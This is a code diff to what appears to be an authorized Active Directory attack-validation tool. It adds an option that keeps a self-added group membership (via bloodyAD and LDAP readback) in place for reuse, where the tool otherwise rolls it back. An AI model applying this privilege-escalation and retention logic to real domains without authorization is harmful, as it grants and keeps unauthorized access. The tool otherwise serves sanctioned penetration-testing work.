@@ -94,12 +94,26 @@ def _principal_short(name: str) -> str:
     return name
 
 
+def _is_current_account(member: str, cfg) -> bool:
+    """Match a retained membership to the configured account and domain."""
+    member = (member or "").strip()
+    domain = (cfg.domain or "").casefold()
+    if "@" in member and member.rsplit("@", 1)[1].casefold() != domain:
+        return False
+    if "\\" in member and member.split("\\", 1)[0].casefold() not in {
+            domain, domain.split(".", 1)[0]}:
+        return False
+    return bool(_principal_short(member).casefold() ==
+                _principal_short(cfg.username or "").casefold())
+
+
 class AddMemberExecutor(ValidationExecutor):
     technique = "ADD-MEMBER"
     technique_class = "acl"
     terminal_kind = "file_write_readback"
     mutating = True
     verified_recipe = True        # validated in an authorized lab 26NOV2026 (a test group, scored proved+clean)
+    retention_supported = True
     pre = frozenset({states.S0_USER_CREDS})
     eff = frozenset({states.S_ACL_CONTROL})
     recipe_ref = ("T3 ADD-MEMBER/ADD-SELF = dacledit read (confirm precondition "
@@ -107,6 +121,23 @@ class AddMemberExecutor(ValidationExecutor):
                   "add groupMember ; nxc ldap --query memberOf (POSITIVE readback = "
                   "the terminal) ; ROLLBACK: remove groupMember + positive_absence "
                   "readback (recipe-known, NOT lab-proven)")
+
+    def can_refresh_identity(self, ctx: ExecutorContext) -> bool:
+        # A fresh password/hash authentication can pick up a newly retained
+        # group membership. A cached Kerberos ticket has a stale PAC.
+        cfg = ctx.config
+        return bool(cfg.retain_access and not cfg.use_kerberos_cache
+                    and (cfg.password is not None or cfg.nt_hash))
+
+    def rescan_after_retained(self, ctx: ExecutorContext, receipt: dict) -> bool:
+        cfg = ctx.config
+        mutation = receipt.get("mutation") or {}
+        terminal = receipt.get("terminal_fact") or {}
+        return bool(receipt.get("complete") and terminal.get("ok") is True
+                    and mutation.get("retained") is True
+                    and not cfg.use_kerberos_cache
+                    and (cfg.password is not None or cfg.nt_hash)
+                    and _is_current_account(terminal.get("member", ""), cfg))
 
     # ---------------------------------------------------------------- params
     def param_specs(self, ctx: ExecutorContext, finding) -> list[ParamSpec]:
@@ -145,7 +176,8 @@ class AddMemberExecutor(ValidationExecutor):
             f"bloodyAD ... --host {dc} add groupMember '{v['group']}' '{v['member']}'",
             f"nxc ldap {dc} <auth> --query \"(sAMAccountName={v['member']})\" memberOf  "
             "(POSITIVE readback = the terminal proof)",
-            "ROLLBACK: bloodyAD ... remove groupMember ... + positive_absence readback",
+            ("RETAIN: leave proved membership in place for reuse" if ctx.config.retain_access
+             else "ROLLBACK: bloodyAD ... remove groupMember ... + positive_absence readback"),
         ]
 
     # ---------------------------------------------------------------- execute
@@ -163,6 +195,10 @@ class AddMemberExecutor(ValidationExecutor):
         gate = {"classifier": "not_required", "op": None}
         mutation = {"applied": False,
                     "rollback": {"performed": False, "method": None, "verified": False}}
+
+        if cfg.retain_access and ctx.composed:
+            errors.append("retention_unsupported_in_composed_chain")
+            return self._artifact(steps, gate, mutation, None, False, errors)
 
         def record(name, argv, res, ok, note=""):
             steps.append(StepRecord(name=name, ok=ok, argv_display=redact_argv(argv),
@@ -226,11 +262,14 @@ class AddMemberExecutor(ValidationExecutor):
             extra={"group": group, "member": member},
         )
 
-        # 5) rollback: remove the member, verify non-vacuously -----------------
-        if not ctx.composed:
+        # 5) Keep only a proved membership. Failed readback still tears down.
+        if ok and cfg.retain_access:
+            mutation["retained"] = True
+        elif not ctx.composed:
             self._rollback(ctx, cfg, group, member, member_short, mutation, steps, errors, record)
 
-        complete = bool(ok and (ctx.composed or mutation["rollback"]["performed"]))
+        complete = bool(ok and (ctx.composed or mutation.get("retained")
+                                or mutation["rollback"]["performed"]))
         artifact = self._artifact(steps, gate, mutation, terminal_fact, complete, errors)
         if ctx.composed and mutation["applied"]:
             artifact["teardown_obligation"] = {"args": (group, member, member_short,)}
